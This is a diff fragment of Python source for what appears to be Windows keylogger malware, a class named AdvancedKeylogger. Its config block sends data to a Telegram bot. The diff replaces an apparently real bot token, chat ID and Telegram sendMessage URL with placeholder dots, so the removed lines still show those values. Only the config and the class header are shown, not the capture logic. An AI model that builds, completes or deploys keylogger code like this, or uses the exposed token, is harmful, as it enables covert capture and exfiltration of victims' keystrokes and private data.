@@ -13,9 +13,9 @@ import ctypes
 from ctypes import wintypes
 
 # TELEGRAM CONFIG
-BOT_TOKEN = "8360851795:AAHLCzgEaXGqc46zlMGBIxcmet3jUxqsroU"
-CHAT_ID = "5354211098"
-TELEGRAM_URL = f"https://api.telegram.org/bot8360851795:AAHLCzgEaXGqc46zlMGBIxcmet3jUxqsroU/sendMessage"
+BOT_TOKEN = "............................"
+CHAT_ID = "....................."
+TELEGRAM_URL = f"https://api.telegram.org/bot........../sendMessage"
 
 class AdvancedKeylogger:
     def __init__(self):
